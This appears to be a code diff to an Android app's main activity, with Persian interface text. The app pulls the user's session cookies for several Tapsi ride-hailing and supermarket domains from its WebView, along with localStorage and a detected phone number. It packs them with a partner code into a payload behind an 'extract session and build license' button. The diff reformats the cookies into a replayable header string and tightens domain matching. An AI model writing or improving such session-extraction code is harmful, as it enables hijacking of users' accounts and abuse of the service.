@@ -54,10 +54,12 @@ import java.net.HttpURLConnection;
 import java.net.URL;
 import java.nio.charset.StandardCharsets;
 import java.text.SimpleDateFormat;
+import java.util.ArrayList;
 import java.util.Collections;
 import java.util.Date;
 import java.util.LinkedHashMap;
 import java.util.LinkedHashSet;
+import java.util.List;
 import java.util.Locale;
 import java.util.Map;
 import java.util.Set;
@@ -681,12 +683,23 @@ public class MainActivity extends Activity {
         CookieManager cm = CookieManager.getInstance();
         cm.flush();
 
-        // جمع‌آوری کوکی‌ها با حفظ دامنه دقیق هر کوکی (بدون تداخل بین tapsi.cab و tapsi.markets/ir)
-        JSONArray scopedCookies = new JSONArray();
-        Map<String, String> cookiesCab = collectCookiesForOriginSet(cm, observedCabOrigins);
-        Map<String, String> cookiesIr = collectCookiesForOriginSet(cm, observedIrOrigins);
+        // جمع‌آوری دقیق کوکی هر دامنه بدون تداخل (کوکی‌های tapsi.cab همیشه در ابتدا برای سازگاری کامل با همه کلاینت‌ها)
+        Map<String, String> cookiesCab = collectCookiesForSpecificSuffix(cm, observedCabOrigins, "tapsi.cab");
+        Map<String, String> cookiesIr = collectCookiesForSpecificSuffix(cm, observedIrOrigins, "tapsi.ir");
         Map<String, String> cookiesMarkets = collectCookiesForSpecificSuffix(cm, observedIrOrigins, "tapsi.markets");
         Map<String, String> cookiesShop = collectCookiesForSpecificSuffix(cm, observedIrOrigins, "tapsi.shop");
+
+        if (cookiesCab.isEmpty()) {
+            updateStatusBadge("❌ وارد حساب تپسی نشده‌اید", COLOR_ERROR);
+            showResultCard(
+                    "❌ اطلاعات حساب تپسی ناقص است!",
+                    "",
+                    "ابتدا با شماره موبایل وارد حساب تپسی (app.tapsi.cab) شوید، سپس وارد سوپرمارکت شده و دکمه ساخت لایسنس را بزنید.",
+                    COLOR_ERROR,
+                    false
+            );
+            return;
+        }
 
         if (cookiesIr.isEmpty() && cookiesMarkets.isEmpty() && !currentUrl.contains("tapsi.markets")) {
             updateStatusBadge("❌ وارد سوپرمارکت نشده‌اید", COLOR_ERROR);
@@ -700,12 +713,15 @@ public class MainActivity extends Activity {
             return;
         }
 
-        appendScopedCookies(scopedCookies, cookiesCab, ".tapsi.cab");
-        appendScopedCookies(scopedCookies, cookiesIr, ".tapsi.ir");
-        appendScopedCookies(scopedCookies, cookiesMarkets, ".tapsi.markets");
-        appendScopedCookies(scopedCookies, cookiesShop, ".tapsi.shop");
+        // ترتیب استاندارد: tapsi.cab اول، سپس tapsi.ir، tapsi.markets، tapsi.shop
+        List<String> cookiePairs = new ArrayList<>();
+        Set<String> seenExactPairs = new LinkedHashSet<>();
+        appendFlatCookies(cookiePairs, seenExactPairs, cookiesCab);
+        appendFlatCookies(cookiePairs, seenExactPairs, cookiesIr);
+        appendFlatCookies(cookiePairs, seenExactPairs, cookiesMarkets);
+        appendFlatCookies(cookiePairs, seenExactPairs, cookiesShop);
 
-        final String cookiesJson = scopedCookies.length() > 0 ? scopedCookies.toString() : "empty";
+        final String cookiesStr = !cookiePairs.isEmpty() ? TextUtils.join("; ", cookiePairs) : "empty";
 
         isBusy = true;
         updateStatusBadge("⏳ در حال استخراج نشست...", COLOR_WARNING);
@@ -723,7 +739,7 @@ public class MainActivity extends Activity {
                             localStorageData = "{}";
                         }
 
-                        if ("empty".equals(cookiesJson) && "{}".equals(localStorageData.trim())) {
+                        if ("empty".equals(cookiesStr) && "{}".equals(localStorageData.trim())) {
                             isBusy = false;
                             extractBtn.setEnabled(true);
                             extractBtn.setText("⚡ استخراج و ساخت لایسنس");
@@ -732,10 +748,10 @@ public class MainActivity extends Activity {
                             return;
                         }
 
-                        String detectedPhone = detectPhoneFromText(localStorageData + " " + cookiesJson);
+                        String detectedPhone = detectPhoneFromText(localStorageData + " " + cookiesStr);
 
                         JSONObject payload = new JSONObject();
-                        payload.put("cookies", cookiesJson);
+                        payload.put("cookies", cookiesStr);
                         payload.put("local_storage", localStorageData);
                         payload.put("phone_number", detectedPhone);
                         payload.put("partner_code", partnerCode.trim().toUpperCase(Locale.US));
@@ -988,27 +1004,23 @@ public class MainActivity extends Activity {
         resultCard.setVisibility(View.VISIBLE);
     }
 
-    private Map<String, String> collectCookiesForOriginSet(CookieManager cm, Set<String> origins) {
-        Map<String, String> map = new LinkedHashMap<>();
-        Set<String> snapshot;
-        synchronized (origins) {
-            snapshot = new LinkedHashSet<>(origins);
-        }
-        for (String u : snapshot) {
-            parseCookieStringIntoMap(cm.getCookie(u), map);
-        }
-        return map;
-    }
-
     private Map<String, String> collectCookiesForSpecificSuffix(CookieManager cm, Set<String> origins, String hostSuffix) {
         Map<String, String> map = new LinkedHashMap<>();
         Set<String> snapshot;
         synchronized (origins) {
             snapshot = new LinkedHashSet<>(origins);
         }
+        String suffixLower = hostSuffix.toLowerCase(Locale.US);
         for (String u : snapshot) {
-            if (u != null && u.toLowerCase(Locale.US).contains(hostSuffix)) {
-                parseCookieStringIntoMap(cm.getCookie(u), map);
+            if (u == null) continue;
+            try {
+                String host = Uri.parse(u).getHost();
+                if (host == null) continue;
+                String hl = host.toLowerCase(Locale.US);
+                if (hl.equals(suffixLower) || hl.endsWith("." + suffixLower)) {
+                    parseCookieStringIntoMap(cm.getCookie(u), map);
+                }
+            } catch (Exception ignored) {
             }
         }
         return map;
@@ -1030,15 +1042,11 @@ public class MainActivity extends Activity {
         }
     }
 
-    private void appendScopedCookies(JSONArray target, Map<String, String> map, String domain) {
+    private void appendFlatCookies(List<String> target, Set<String> seenExactPairs, Map<String, String> map) {
         for (Map.Entry<String, String> e : map.entrySet()) {
-            try {
-                JSONObject obj = new JSONObject();
-                obj.put("name", e.getKey());
-                obj.put("value", e.getValue());
-                obj.put("domain", domain);
-                target.put(obj);
-            } catch (Exception ignored) {
+            String pair = e.getKey() + "=" + e.getValue();
+            if (seenExactPairs.add(pair)) {
+                target.add(pair);
             }
         }
     }
